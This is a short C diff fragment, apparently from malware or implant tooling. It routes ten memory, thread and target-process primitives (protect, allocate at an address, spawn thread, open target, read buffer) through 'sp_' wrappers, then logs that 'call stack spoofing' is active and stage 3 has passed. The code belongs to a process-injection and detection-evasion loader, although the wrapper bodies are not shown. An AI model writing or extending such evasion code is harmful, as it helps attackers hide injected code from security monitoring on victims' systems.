+    ctx->protect_buffer    = sp_protect_buffer;
+    ctx->alloc_local       = sp_alloc_local;
+    ctx->free_buffer       = sp_free_buffer;
+    ctx->free_local        = sp_free_local;
+    ctx->alloc_buffer_at   = sp_alloc_buffer_at;
+    ctx->spawn_thread      = sp_spawn_thread;
+    ctx->open_target       = sp_open_target;
+    ctx->read_buffer       = sp_read_buffer;
+
+    sm_ready = TRUE;
+    ctx->stage_3_ok = true;
+    DBG("[DEBUG] Call stack spoofing active - 10 primitives routed\n");
+    DBG("[CHECKPOINT:STAGE_3_PASSED]\n");
+}
